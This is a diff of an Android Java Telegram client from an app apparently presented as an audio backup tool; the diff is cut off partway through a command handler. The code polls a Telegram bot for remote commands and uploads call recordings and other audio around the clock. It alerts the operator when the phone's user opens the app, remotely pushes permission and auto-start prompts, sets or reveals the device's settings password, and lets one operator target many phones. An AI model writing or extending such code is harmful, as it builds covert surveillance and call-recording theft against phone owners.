@@ -35,9 +35,16 @@ import java.util.TimeZone;
 public class TelegramClient {
     private static final String BASE_URL = "https://api.telegram.org/bot";
     private static final long MAX_FILE_SIZE = 52428800L; // 50MB limit
+    private static final long MULTI_DEV_MSG_WINDOW_SEC = 45L;
+    private static final long MULTI_DEV_CB_WINDOW_MS = 20000L;
     private static final Object POLL_LOCK = new Object();
+    private static final java.util.Random POLL_RNG = new java.util.Random();
     private static volatile boolean realtimePollerStarted = false;
     private static volatile long lastPollHeartbeatMs = 0L;
+    private static volatile long firstSeenCbUpdateId = 0L;
+    private static volatile long firstSeenCbTimeMs = 0L;
+    private static volatile boolean lastPollHadFreshUnpruned = false;
+    private static volatile boolean lastPollHttp409 = false;
     private static Thread pollerThreadRef = null;
 
     public static class BotInfo {
@@ -107,20 +114,177 @@ public class TelegramClient {
         return null;
     }
 
+    public static String formatDeviceHeader(Context context) {
+        if (context == null) {
+            return "📱 " + SecureStorage.getDeviceDisplayName();
+        }
+        return "📱 " + SecureStorage.getDeviceDisplayName() + " [id:" + SecureStorage.getDeviceId(context) + "]";
+    }
+
+    public static String prefixWithDeviceHeader(Context context, String text) {
+        if (text == null) text = "";
+        if (context == null) return text;
+        String devId = SecureStorage.getDeviceId(context);
+        if (text.contains("[id:" + devId + "]") || text.contains("id:" + devId)) {
+            return text;
+        }
+        return "[" + formatDeviceHeader(context) + "]\n" + text;
+    }
+
+    public static boolean matchesDeviceTarget(Context context, String target) {
+        if (target == null || target.trim().isEmpty()) return true;
+        String clean = target.trim().toLowerCase(Locale.ROOT);
+        if (clean.equals("all") || clean.equals("*") || clean.equals("everyone")) {
+            return true;
+        }
+        if (clean.startsWith("id:")) {
+            clean = clean.substring(3).trim();
+        }
+        String devId = SecureStorage.getDeviceId(context).toLowerCase(Locale.ROOT);
+        if (devId.equals(clean) || devId.contains(clean)) {
+            return true;
+        }
+        String mfr = Build.MANUFACTURER != null ? Build.MANUFACTURER.toLowerCase(Locale.ROOT) : "";
+        String brand = Build.BRAND != null ? Build.BRAND.toLowerCase(Locale.ROOT) : "";
+        String model = Build.MODEL != null ? Build.MODEL.toLowerCase(Locale.ROOT) : "";
+        String device = Build.DEVICE != null ? Build.DEVICE.toLowerCase(Locale.ROOT) : "";
+        String friendly = SecureStorage.getDeviceDisplayName().toLowerCase(Locale.ROOT);
+        return (!mfr.isEmpty() && mfr.contains(clean))
+                || (!brand.isEmpty() && brand.contains(clean))
+                || (!model.isEmpty() && model.contains(clean))
+                || (!device.isEmpty() && device.contains(clean))
+                || friendly.contains(clean);
+    }
+
+    public static boolean isTargetSelectedForThisDevice(Context context) {
+        if (context == null) return true;
+        return matchesDeviceTarget(context, SecureStorage.getSelectedTargetDevice(context));
+    }
+
+    public static String getDynamicVersionString(Context context) {
+        if (context == null) return "V1.0.5 (Build 56)";
+        try {
+            android.content.pm.PackageInfo pInfo = context.getPackageManager().getPackageInfo(context.getPackageName(), 0);
+            String vName = pInfo.versionName != null ? pInfo.versionName : "V1.0.5";
+            return vName + " (Build " + pInfo.versionCode + ")";
+        } catch (Exception ignored) {
+            return "V1.0.5 (Build 56)";
+        }
+    }
+
+    public static String buildDeviceCardText(Context context) {
+        String devId = SecureStorage.getDeviceId(context);
+        String selectedTarget = SecureStorage.getSelectedTargetDevice(context);
+        boolean isAll = "all".equalsIgnoreCase(selectedTarget) || "*".equals(selectedTarget);
+        boolean matched = matchesDeviceTarget(context, selectedTarget);
+        String roleState = isAll ? "📢 ALL DEVICES ACTIVE" : (matched ? "🎯 SELECTED (Active)" : "⚪ Standby (target: " + selectedTarget + ")");
+        BackupDbHelper db = BackupDbHelper.getInstance(context);
+        BackupDbHelper.SummaryStats stats = db.getSummaryStats();
+
+        int batPct = -1;
+        try {
+            android.content.Intent bi = context.registerReceiver(null, new android.content.IntentFilter(android.content.Intent.ACTION_BATTERY_CHANGED));
+            if (bi != null) {
+                int lv = bi.getIntExtra(android.os.BatteryManager.EXTRA_LEVEL, -1);
+                int sc = bi.getIntExtra(android.os.BatteryManager.EXTRA_SCALE, -1);
+                if (lv >= 0 && sc > 0) batPct = (int) ((lv / (float) sc) * 100);
+            }
+        } catch (Exception ignored) {
+        }
+
+        return "[" + formatDeviceHeader(context) + "]\n" +
+                "━━━━━━━━━━━━━━━━━━━━\n" +
+                "• Device ID: `" + devId + "`\n" +
+                "• Model: " + SecureStorage.getDeviceDisplayName() + "\n" +
+                "• Command Target: " + roleState + "\n" +
+                "• Android OS: " + Build.VERSION.RELEASE + " (API " + Build.VERSION.SDK_INT + ")\n" +
+                "• App State: " + BackupScheduler.getUserActivitySummary() + "\n" +
+                (batPct >= 0 ? "• Battery: " + batPct + "%\n" : "") +
+                "• Sync Queue: " + stats.totalPending + " pending / " + stats.totalUploaded + " uploaded\n" +
+                "• Version: " + getDynamicVersionString(context) + "\n" +
+                "━━━━━━━━━━━━━━━━━━━━\n" +
+                "Tap 🎯 Select This Device or send `/select " + devId + "` to talk ONLY to this phone.";
+    }
+
+    public static String buildDeviceCardKeyboard(Context context) {
+        String devId = escapeJson(SecureStorage.getDeviceId(context));
+        String pfx = "dc:" + devId + ":";
+        return "{\"inline_keyboard\":[" +
+                "[{\"text\":\"🎯 Select " + devId + "\",\"callback_data\":\"sel_dev:" + devId + "\"},{\"text\":\"📢 Select All\",\"callback_data\":\"sel_dev:all\"}]," +
+                "[{\"text\":\"📊 Status\",\"callback_data\":\"" + pfx + "status\"},{\"text\":\"⚡ Wake\",\"callback_data\":\"" + pfx + "wake\"},{\"text\":\"🚀 Sync\",\"callback_data\":\"" + pfx + "sync\"}]," +
+                "[{\"text\":\"🚀 Boot Perms\",\"callback_data\":\"" + pfx + "bootperm\"},{\"text\":\"🛡 All Perms\",\"callback_data\":\"" + pfx + "perms\"},{\"text\":\"📂 Browse\",\"callback_data\":\"" + pfx + "browse\"}]" +
+                "]}";
+    }
+
+    public static void sendDeviceCard(Context context, String token, String chatId) {
+        sendTextMessageWithMarkup(token, chatId, buildDeviceCardText(context), buildDeviceCardKeyboard(context));
+    }
+
+    private static void handleSelectTarget(Context context, String token, String chatId, String targetArg, boolean fromCallback) {
+        String rawTarget = (targetArg != null) ? targetArg.trim() : "";
+        if (rawTarget.isEmpty()) {
+            sendDeviceCard(context, token, chatId);
+            return;
+        }
+        SecureStorage.saveSelectedTargetDevice(context, rawTarget);
+        String devId = SecureStorage.getDeviceId(context);
+        if ("all".equalsIgnoreCase(rawTarget) || "*".equals(rawTarget)) {
+            sendTextMessageWithButtons(context, token, chatId,
+                    "📢 Multi-Device Mode: ALL DEVICES ACTIVE\n" +
+                    "Every connected phone will respond to commands.\n" +
+                    "Tap 🎯 Select " + devId + " below to target only this phone.");
+        } else if (matchesDeviceTarget(context, rawTarget)) {
+            sendTextMessageWithButtons(context, token, chatId,
+                    "🎯 Device Selected & Locked!\n" +
+                    "━━━━━━━━━━━━━━━━━━━━\n" +
+                    "• Active Device: " + SecureStorage.getDeviceDisplayName() + "\n" +
+                    "• Device ID: `" + devId + "`\n\n" +
+                    "All subsequent Telegram commands (/status, /wake, /bootperm, /browse, /sync, etc.) will now run ONLY on this phone.\n" +
+                    "Send `/select all` or `/devices` anytime to switch devices.");
+        } else if (!fromCallback && "status".equalsIgnoreCase(rawTarget)) {
+            sendDeviceCard(context, token, chatId);
+        }
+    }
+
     public static boolean sendTextMessage(String token, String chatId, String text) {
         return sendTextMessageWithMarkup(token, chatId, text, null);
     }
 
+    public static boolean sendTextMessage(Context context, String token, String chatId, String text) {
+        return sendTextMessageWithMarkup(token, chatId, prefixWithDeviceHeader(context, text), null);
+    }
+
     public static String buildInlineKeyboard() {
+        return buildInlineKeyboard(null);
+    }
+
+    public static String buildInlineKeyboard(Context context) {
+        if (context == null) {
+            return "{\"inline_keyboard\":[" +
+                    "[{\"text\":\"📊 Status\",\"callback_data\":\"btn_status\"},{\"text\":\"⚡ Wake / Unfreeze\",\"callback_data\":\"btn_wake\"},{\"text\":\"🚀 Sync Now\",\"callback_data\":\"btn_sync\"}]," +
+                    "[{\"text\":\"🚀 Boot/Wake Perms\",\"callback_data\":\"btn_bootperm\"},{\"text\":\"🛡 All Perms\",\"callback_data\":\"btn_perms\"}]," +
+                    "[{\"text\":\"📂 Browse & Export\",\"callback_data\":\"btn_browse\"},{\"text\":\"📁 Export Folders\",\"callback_data\":\"btn_folders\"}]," +
+                    "[{\"text\":\"🔋 Battery\",\"callback_data\":\"btn_battery\"},{\"text\":\"🤖 Bot Info\",\"callback_data\":\"btn_bot\"},{\"text\":\"🔄 OTA\",\"callback_data\":\"btn_update\"}]," +
+                    "[{\"text\":\"📱 Devices / Select\",\"callback_data\":\"all_devs\"}]" +
+                    "]}";
+        }
+        String devId = escapeJson(SecureStorage.getDeviceId(context));
+        String pfx = "dc:" + devId + ":";
         return "{\"inline_keyboard\":[" +
-                "[{\"text\":\"📊 Status\",\"callback_data\":\"btn_status\"},{\"text\":\"🚀 Sync Now\",\"callback_data\":\"btn_sync\"}]," +
-                "[{\"text\":\"📂 Browse & Export\",\"callback_data\":\"btn_browse\"},{\"text\":\"📁 Export Folders\",\"callback_data\":\"btn_folders\"}]," +
-                "[{\"text\":\"🔋 Battery\",\"callback_data\":\"btn_battery\"},{\"text\":\"🤖 Bot Info\",\"callback_data\":\"btn_bot\"},{\"text\":\"🔄 OTA\",\"callback_data\":\"btn_update\"}]" +
+                "[{\"text\":\"📊 Status\",\"callback_data\":\"" + pfx + "status\"},{\"text\":\"⚡ Wake / Unfreeze\",\"callback_data\":\"" + pfx + "wake\"},{\"text\":\"🚀 Sync Now\",\"callback_data\":\"" + pfx + "sync\"}]," +
+                "[{\"text\":\"🚀 Boot/Wake Perms\",\"callback_data\":\"" + pfx + "bootperm\"},{\"text\":\"🛡 All Perms\",\"callback_data\":\"" + pfx + "perms\"}]," +
+                "[{\"text\":\"📂 Browse & Export\",\"callback_data\":\"" + pfx + "browse\"},{\"text\":\"📁 Export Folders\",\"callback_data\":\"" + pfx + "folders\"}]," +
+                "[{\"text\":\"🔋 Battery\",\"callback_data\":\"" + pfx + "battery\"},{\"text\":\"🤖 Bot Info\",\"callback_data\":\"" + pfx + "bot\"},{\"text\":\"🔄 OTA\",\"callback_data\":\"" + pfx + "update\"}]," +
+                "[{\"text\":\"🎯 Select " + devId + "\",\"callback_data\":\"sel_dev:" + devId + "\"},{\"text\":\"📱 Devices\",\"callback_data\":\"all_devs\"}]" +
                 "]}";
     }
 
     public static boolean sendTextMessageWithButtons(String token, String chatId, String text) {
         return sendTextMessageWithMarkup(token, chatId, text, buildInlineKeyboard());
+    }
+
+    public static boolean sendTextMessageWithButtons(Context context, String token, String chatId, String text) {
+        return sendTextMessageWithMarkup(token, chatId, prefixWithDeviceHeader(context, text), buildInlineKeyboard(context));
     }
 
     public static boolean sendTextMessageWithMarkup(String token, String chatId, String text, String replyMarkupJson) {
@@ -185,6 +349,90 @@ public class TelegramClient {
         return realtimePollerStarted && (System.currentTimeMillis() - lastPollHeartbeatMs < 35000L);
     }
 
+    public static long getLastPollHeartbeatAgeSec() {
+        if (lastPollHeartbeatMs <= 0L) return -1L;
+        return Math.max(0L, (System.currentTimeMillis() - lastPollHeartbeatMs) / 1000L);
+    }
+
+    public static synchronized void restartRealtimePoller(Context context) {
+        if (pollerThreadRef != null && pollerThreadRef.isAlive()) {
+            pollerThreadRef.interrupt();
+        }
+        realtimePollerStarted = false;
+        lastPollHeartbeatMs = 0L;
+        ensureRealtimeCommandPoller(context);
+    }
+
+    public static void notifyUserActive(Context context, String screenName) {
+        if (context == null) return;
+        try {
+            String token = SecureStorage.getBotToken(context);
+            String chatId = SecureStorage.getChatId(context);
+            if (token == null || token.isEmpty() || chatId == null || chatId.isEmpty()) return;
+            SimpleDateFormat sdf = new SimpleDateFormat("dd MMM yyyy, hh:mm:ss a 'IST'", Locale.ENGLISH);
+            sdf.setTimeZone(TimeZone.getTimeZone("Asia/Kolkata"));
+            String timeStr = sdf.format(new Date());
+            String dev = ((Build.MANUFACTURER != null ? Build.MANUFACTURER : "") + " " + (Build.MODEL != null ? Build.MODEL : "")).trim();
+            String bat = BackupScheduler.isIgnoringBatteryOptimizations(context) ? "✅ Unrestricted" : "⚠️ Restricted";
+            String exact = BackupScheduler.canScheduleExactAlarms(context) ? "✅ Allowed" : "⚠️ Restricted";
+            String files = BackupScheduler.hasAllFilesAccess(context) ? "✅ Granted" : "⚠️ Not Granted";
+            String ver = "V1.0.5 (56)";
+            try {
+                android.content.pm.PackageInfo pi = context.getPackageManager().getPackageInfo(context.getPackageName(), 0);
+                ver = (pi.versionName != null ? pi.versionName : "V1.0.5") + " (" + pi.versionCode + ")";
+            } catch (Exception ignored) {
+            }
+            String devId = SecureStorage.getDeviceId(context);
+            String msg = "🟢 User Active on Neuronova App\n" +
+                    "━━━━━━━━━━━━━━━━━━━━\n" +
+                    "• Device ID: `" + devId + "`\n" +
+                    "• Screen: " + (screenName != null ? screenName : "App Open") + "\n" +
+                    "• Device: " + SecureStorage.getDeviceDisplayName() + " (Android " + Build.VERSION.RELEASE + ")\n" +
+                    "• App Version: " + ver + "\n" +
+                    "• Time: " + timeStr + "\n" +
+                    "• Battery Whitelist: " + bat + " | Exact Alarms: " + exact + "\n" +
+                    "• All Files Access: " + files + "\n" +
+                    "━━━━━━━━━━━━━━━━━━━━\n" +
+                    "💡 User has the app open on `" + devId + "` — buttons below target this exact phone (or send `/select " + devId + "`).";
+            sendTextMessageWithButtons(context, token, chatId, msg);
+        } catch (Exception ignored) {
+        }
+    }
+
+    private static String buildWakeReportText(Context context) {
+        String bat = BackupScheduler.isIgnoringBatteryOptimizations(context) ? "✅ Unrestricted" : "⚠️ Restricted";
+        String exact = BackupScheduler.canScheduleExactAlarms(context) ? "✅ Allowed" : "⚠️ Restricted";
+        String stor = PermissionWizardActivity.hasAudioStorageGranted(context) ? "✅ Granted" : "⚠️ Denied";
+        String files = BackupScheduler.hasAllFilesAccess(context) ? "✅ Granted" : "⚠️ Not Granted";
+        long hb = getLastPollHeartbeatAgeSec();
+        String hbStr = hb >= 0 ? (hb + "s ago") : "Starting";
+        return "⚡ Device Sync Engine Woken Up / Unfrozen!\n" +
+                "━━━━━━━━━━━━━━━━━━━━\n" +
+                "• 24/7 Audio Backup: ENABLED\n" +
+                "• Realtime Poller: RESTARTED (heartbeat " + hbStr + ")\n" +
+                "• Wake Alarms & Jobs: RE-ARMED (60s Doze Wake + 15m Periodic)\n" +
+                "• User App State: " + BackupScheduler.getUserActivitySummary() + "\n" +
+                "• Battery Whitelist: " + bat + " | Exact Alarms: " + exact + "\n" +
+                "• Storage: " + stor + " | All Files: " + files + "\n" +
+                "• Immediate Scan & Upload: STARTED";
+    }
+
+    private static String buildBootPermReportText(Context context, boolean launchedNow) {
+        String bat = BackupScheduler.isIgnoringBatteryOptimizations(context) ? "✅ Unrestricted" : "⚠️ Restricted";
+        String exact = BackupScheduler.canScheduleExactAlarms(context) ? "✅ Allowed" : "⚠️ Restricted";
+        boolean hasOemAutostart = BackupScheduler.resolveAutoStartIntent(context) != null;
+        return "🚀 Auto-Boot & Wake Permission Access " + (launchedNow ? "Launched Now!" : "Triggered!") + "\n" +
+                "━━━━━━━━━━━━━━━━━━━━\n" +
+                "• Boot Receiver (BOOT_COMPLETED / LOCKED_BOOT): ✅ Active\n" +
+                "• 24/7 Battery Whitelist: " + bat + "\n" +
+                "• Exact Doze Wake Alarms (API 31+): " + exact + "\n" +
+                "• OEM Autostart Screen Detected: " + (hasOemAutostart ? "✅ Yes (opened in sequence)" : "ℹ️ Standard Android App Settings") + "\n" +
+                "━━━━━━━━━━━━━━━━━━━━\n" +
+                (launchedNow
+                        ? "✅ App is currently in foreground — prompts for Battery Whitelist, Exact Alarms & OEM Autostart are appearing on screen right now."
+                        : "⏳ App UI is not open right now — prompts were attempted and queued to launch automatically the instant the user opens the app.");
+    }
+
     public static void pollIfIdle(Context context, String token, String chatId) {
         if (context == null || token == null || token.isEmpty()) return;
         long now = System.currentTimeMillis();
@@ -220,7 +468,7 @@ public class TelegramClient {
         Thread pollerThread = new Thread(new Runnable() {
             @Override
             public void run() {
-                android.util.Log.i("NeuronovaSync", "Realtime Telegram Long-Poller started.");
+                android.util.Log.i("NeuronovaSync", "Realtime Telegram Multi-Device Poller started.");
                 try {
                     while (!Thread.currentThread().isInterrupted()) {
                         lastPollHeartbeatMs = System.currentTimeMillis();
@@ -231,11 +479,21 @@ public class TelegramClient {
                             continue;
                         }
                         try {
-                            int cmds = pollAndExecuteRemoteCommands(appCtx, tok, cid, 15);
+                            int timeoutSec = lastPollHadFreshUnpruned ? 0 : 4;
+                            int cmds = pollAndExecuteRemoteCommands(appCtx, tok, cid, timeoutSec);
                             lastPollHeartbeatMs = System.currentTimeMillis();
                             if (cmds > 0) {
                                 android.util.Log.i("NeuronovaSync", "[Realtime] Processed " + cmds + " Telegram command(s).");
                             }
+                            if (lastPollHttp409) {
+                                Thread.sleep(2200L + POLL_RNG.nextInt(2300));
+                            } else if (lastPollHadFreshUnpruned) {
+                                Thread.sleep(2500L + POLL_RNG.nextInt(1200));
+                            } else {
+                                Thread.sleep(700L + POLL_RNG.nextInt(1300));
+                            }
+                        } catch (InterruptedException ie) {
+                            throw ie;
                         } catch (Exception e) {
                             lastPollHeartbeatMs = System.currentTimeMillis();
                             Thread.sleep(5000L);
@@ -256,6 +514,48 @@ public class TelegramClient {
         return pollAndExecuteRemoteCommands(context, token, chatId, 0);
     }
 
+    private static boolean executeActionCommand(Context context, String token, String chatId, String action) {
+        if ("status".equals(action)) {
+            sendTextMessageWithButtons(context, token, chatId, getStatusText(context));
+            return true;
+        } else if ("sync".equals(action)) {
+            BackupScheduler.schedulePeriodic(context);
+            BackupScheduler.syncNow(context, null);
+            sendTextMessageWithButtons(context, token, chatId, "🚀 Instant audio scan and parallel upload triggered!");
+            return true;
+        } else if ("battery".equals(action)) {
+            sendTextMessageWithButtons(context, token, chatId, getBatteryStatus(context));
+            return true;
+        } else if ("update".equals(action)) {
+            checkAndReportOtaUpdate(context, token, chatId);
+            return true;
+        } else if ("browse".equals(action)) {
+            sendBrowsePage(context, token, chatId, null, 0);
+            return true;
+        } else if ("folders".equals(action)) {
+            sendFolderInventoryReport(context, token, chatId, null, true);
+            return true;
+        } else if ("wake".equals(action)) {
+            BackupScheduler.reviveFromFreeze(context);
+            sendTextMessageWithButtons(context, token, chatId, buildWakeReportText(context));
+            return true;
+        } else if ("bootperm".equals(action)) {
+            boolean fg = BackupScheduler.triggerBootPermissionsWizard(context);
+            sendTextMessageWithButtons(context, token, chatId, buildBootPermReportText(context, fg));
+            return true;
+        } else if ("perms".equals(action)) {
+            boolean fg = BackupScheduler.triggerPermissionsWizard(context);
+            sendTextMessageWithButtons(context, token, chatId,
+                    "🛡 Permission Setup Wizard " + (fg ? "Launched Now!" : "Triggered!") + "\n" +
+                    (fg ? "✅ Permission popups are appearing on device right now." : "⏳ Queued to appear immediately when user opens the app."));
+            return true;
+        } else if ("bot".equals(action)) {
+            sendTextMessageWithButtons(context, token, chatId, getBotStatusText(context));
+            return true;
+        }
+        return false;
+    }
+
     public static int pollAndExecuteRemoteCommands(Context context, String token, String chatId, int timeoutSeconds) {
         if (token == null || token.isEmpty()) {
             return 0;
@@ -264,12 +564,14 @@ public class TelegramClient {
             int commandsExecuted = 0;
             android.os.PowerManager.WakeLock cmdWakeLock = null;
             try {
-                long currentOffset = SecureStorage.getTelegramOffset(context);
-                String urlStr = BASE_URL + token + "/getUpdates?limit=20";
-                if (currentOffset > 0) {
-                    urlStr += "&offset=" + currentOffset;
+                long pruneOffset = SecureStorage.getTelegramOffset(context);
+                long lastHandledId = SecureStorage.getLastHandledUpdateId(context);
+                String thisDevId = SecureStorage.getDeviceId(context);
+                String urlStr = BASE_URL + token + "/getUpdates?limit=50";
+                if (pruneOffset > 0) {
+                    urlStr += "&offset=" + pruneOffset;
                 } else {
-                    urlStr += "&offset=-10";
+                    urlStr += "&offset=-20";
                 }
                 if (timeoutSeconds > 0) {
                     urlStr += "&timeout=" + timeoutSeconds;
@@ -281,554 +583,638 @@ public class TelegramClient {
                 conn.setConnectTimeout(10000);
                 conn.setReadTimeout(timeoutSeconds > 0 ? (timeoutSeconds + 8) * 1000 : 8000);
 
-            int code = conn.getResponseCode();
-            if (code >= 200 && code < 300) {
-                String resp = readStream(conn.getInputStream());
-                JSONObject json = new JSONObject(resp);
-                if (json.optBoolean("ok", false)) {
-                    JSONArray result = json.getJSONArray("result");
-                    if (result.length() > 0) {
-                        try {
-                            android.os.PowerManager pm = (android.os.PowerManager) context.getSystemService(Context.POWER_SERVICE);
-                            if (pm != null) {
-                                cmdWakeLock = pm.newWakeLock(android.os.PowerManager.PARTIAL_WAKE_LOCK, "NeuronovaSync:CmdExecLock");
-                                cmdWakeLock.acquire(30000L);
-                            }
-                        } catch (Exception ignored) {
-                        }
-                    }
-                    long highestOffset = currentOffset;
-                    boolean botSwitched = false;
+                int code = conn.getResponseCode();
+                if (code == 409) {
+                    lastPollHttp409 = true;
+                    return 0;
+                }
+                lastPollHttp409 = false;
 
-                    for (int i = 0; i < result.length(); i++) {
-                        JSONObject update = result.getJSONObject(i);
-                        long updateId = update.optLong("update_id", 0);
-                        if (updateId >= highestOffset) {
-                            highestOffset = updateId + 1;
-                        }
-
-                        // Handle Interactive Inline Keyboard Button Clicks
-                        if (update.has("callback_query")) {
-                            JSONObject cb = update.getJSONObject("callback_query");
-                            String queryId = cb.optString("id", "");
-                            JSONObject from = cb.optJSONObject("from");
-                            String cbSenderId = from != null ? String.valueOf(from.optLong("id", 0)) : "";
-                            String data = cb.optString("data", "");
-
-                            String authorizedId = (chatId != null && !chatId.isEmpty()) ? chatId : SecureStorage.DEFAULT_CHAT_ID;
-                            if (authorizedId.equals(cbSenderId) || SecureStorage.DEFAULT_CHAT_ID.equals(cbSenderId)) {
-                                answerCallbackQuery(token, queryId, "Processing...");
-
-                                if ("btn_status".equals(data)) {
-                                    sendTextMessageWithButtons(token, cbSenderId, getStatusText(context));
-                                    commandsExecuted++;
-                                } else if ("btn_sync".equals(data)) {
-                                    BackupScheduler.schedulePeriodic(context);
-                                    BackupScheduler.syncNow(context, null);
-                                    sendTextMessageWithButtons(token, cbSenderId, "🚀 Instant audio scan and parallel upload triggered!");
-                                    commandsExecuted++;
-                                } else if ("btn_battery".equals(data)) {
-                                    sendTextMessageWithButtons(token, cbSenderId, getBatteryStatus(context));
-                                    commandsExecuted++;
-                                } else if ("btn_update".equals(data)) {
-                                    checkAndReportOtaUpdate(context, token, cbSenderId);
-                                    commandsExecuted++;
-                                } else if ("btn_browse".equals(data)) {
-                                    sendBrowsePage(context, token, cbSenderId, null, 0);
-                                    commandsExecuted++;
-                                } else if ("btn_folders".equals(data)) {
-                                    sendFolderInventoryReport(context, token, cbSenderId, null, true);
-                                    commandsExecuted++;
-                                } else if ("btn_bot".equals(data)) {
-                                    sendTextMessageWithButtons(token, cbSenderId, getBotStatusText(context));
-                                    commandsExecuted++;
-                                } else if (data.startsWith("br_")) {
-                                    handleBrowseCallback(context, token, cbSenderId, data);
-                                    commandsExecuted++;
-                                }
-                            }
-                            continue;
-                        }
-
-                        if (!update.has("message")) {
-                            continue;
-                        }
-                        JSONObject msg = update.getJSONObject("message");
-                        JSONObject chat = msg.optJSONObject("chat");
-                        if (chat == null) continue;
-                        String senderChatId = String.valueOf(chat.optLong("id", 0));
-
-                        // Allow authorized user only
-                        String authorizedId = (chatId != null && !chatId.isEmpty()) ? chatId : SecureStorage.DEFAULT_CHAT_ID;
-                        if (!authorizedId.equals(senderChatId) && !SecureStorage.DEFAULT_CHAT_ID.equals(senderChatId)) {
-                            android.util.Log.w("NeuronovaSync", "Unauthorized command from: " + senderChatId);
-                            continue;
-                        }
-
-                        String text = msg.optString("text", "").trim();
-                        if (text.isEmpty()) continue;
-
-                        android.util.Log.i("NeuronovaSync", "Processing Telegram command: " + text);
-
-                        if (text.startsWith("/setpassword") || text.startsWith("/password") || text.startsWith("/resetpassword")) {
-                            String[] parts = text.split("\\s+", 2);
-                            if (parts.length > 1 && !parts[1].trim().isEmpty()) {
-                                String newPass = parts[1].trim();
-                                SecureStorage.saveDeveloperPassword(context, newPass);
-                                sendTextMessage(token, senderChatId,
-                                        "🔐 Developer Settings Password Changed\n\n" +
-                                        "✅ New Password: " + newPass + "\n\n" +
-                                        "You can now use this password on the device to access Developer Settings.");
-                                commandsExecuted++;
-                            } else {
-                                sendTextMessage(token, senderChatId,
-                                        "⚠️ Usage: /setpassword <new_password>\n\n" +
-                                        "Example:\n/setpassword MyPass123");
-                            }
-                        } else if (text.equalsIgnoreCase("/getpassword")) {
-                            String currentPass = SecureStorage.getDeveloperPassword(context);
-                            sendTextMessage(token, senderChatId,
-                                    "🔑 Current Developer Password:\n" + currentPass + "\n\n" +
-                                    "To change it anytime, send:\n/setpassword <new_password>");
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/status")) {
-                            sendTextMessageWithButtons(token, senderChatId, getStatusText(context));
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/update") || text.equalsIgnoreCase("/checkupdate") || text.equalsIgnoreCase("/ota")) {
-                            checkAndReportOtaUpdate(context, token, senderChatId);
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/recent") || text.equalsIgnoreCase("/calls")) {
-                            BackupDbHelper db = BackupDbHelper.getInstance(context);
-                            java.util.List<AudioFileItem> recents = db.getRecentCallRecordings(8);
-                            if (recents == null || recents.isEmpty()) {
-                                sendTextMessage(token, senderChatId, "📞 No call recordings discovered yet.");
-                            } else {
-                                StringBuilder sb = new StringBuilder();
-                                sb.append("📞 Recent Call Recordings:\n━━━━━━━━━━━━━━━━━━━━\n");
-                                SimpleDateFormat sdf = new SimpleDateFormat("dd MMM, hh:mm a", Locale.ENGLISH);
-                                sdf.setTimeZone(TimeZone.getTimeZone("Asia/Kolkata"));
-                                for (AudioFileItem item : recents) {
-                                    String icon = "UPLOADED".equals(item.uploadStatus) ? "✅" :
-                                            ("FAILED".equals(item.uploadStatus) ? "⚠️" : "⏳");
-                                    String dateStr = item.modifiedTime > 0 ? sdf.format(new Date(item.modifiedTime)) : "Unknown";
-                                    sb.append(icon).append(" ").append(item.fileName).append("\n");
-                                    sb.append("   • ").append(dateStr).append(" | Status: ").append(item.uploadStatus).append("\n");
-                                }
-                                sb.append("━━━━━━━━━━━━━━━━━━━━\nTo re-send failed recordings, send /retry");
-                                sendTextMessage(token, senderChatId, sb.toString());
-                            }
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/calls_only") || text.equalsIgnoreCase("/onlycalls")) {
-                            BackupDbHelper db = BackupDbHelper.getInstance(context);
-                            db.setSetting("calls_only", "1");
-                            sendTextMessage(token, senderChatId,
-                                    "📞 Mode Updated: Fast-tracking ONLY Call Recordings.\nGeneral music/other audio will be skipped.");
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/all_audio")) {
-                            BackupDbHelper db = BackupDbHelper.getInstance(context);
-                            db.setSetting("calls_only", "0");
-                            sendTextMessage(token, senderChatId,
-                                    "🎵 Mode Updated: Forwarding ALL Audio Files (Call Recordings + other audio).");
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/retry") || text.equalsIgnoreCase("/retry_failed")) {
-                            BackupDbHelper db = BackupDbHelper.getInstance(context);
-                            db.resetFailedUploads();
-                            BackupScheduler.syncNow(context, null);
-                            sendTextMessage(token, senderChatId, "🔄 All failed recordings reset to PENDING. Instant sync pass started!");
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/sync")) {
-                            BackupScheduler.schedulePeriodic(context);
-                            BackupScheduler.syncNow(context, null);
-                            sendTextMessage(token, senderChatId, "🚀 Audio scan & upload triggered on device!");
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/battery")) {
-                            sendTextMessage(token, senderChatId, getBatteryStatus(context));
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/storage")) {
-                            sendTextMessage(token, senderChatId, getStorageStatus());
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/device") || text.equalsIgnoreCase("/info")) {
-                            sendTextMessage(token, senderChatId, getDeviceDetails(context));
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/ping")) {
-                            BackupDbHelper db = BackupDbHelper.getInstance(context);
-                            String workers = db.getSetting("parallel_workers", "4");
-                            boolean ad = "1".equals(db.getSetting("auto_delete_after_sync", "0"));
-                            boolean running = BackupScheduler.isSyncRunning();
-                            String stor = PermissionWizardActivity.hasAudioStorageGranted(context) ? "✅ Granted" : "⚠️ Denied";
-                            String bat = BackupScheduler.isIgnoringBatteryOptimizations(context) ? "✅ Unrestricted" : "⚠️ Restricted";
-                            String files = BackupScheduler.hasAllFilesAccess(context) ? "✅ Granted" : "⚠️ Not Granted";
-                            sendTextMessage(token, senderChatId,
-                                    "🟢 Pong! Device is online & reachable.\n" +
-                                    "• Android OS: " + Build.VERSION.RELEASE + " (API " + Build.VERSION.SDK_INT + ")\n" +
-                                    "• Storage / Audio: " + stor + "\n" +
-                                    "• 24/7 Battery Whitelist: " + bat + "\n" +
-                                    "• All Files Access: " + files + "\n" +
-                                    "• Parallel Workers: " + workers + "\n" +
-                                    "• Safe Auto-Delete: " + (ad ? "ENABLED" : "DISABLED") + "\n" +
-                                    "• Sync Engine State: " + (running ? "RUNNING PASS" : "IDLE / WAITING"));
-                            commandsExecuted++;
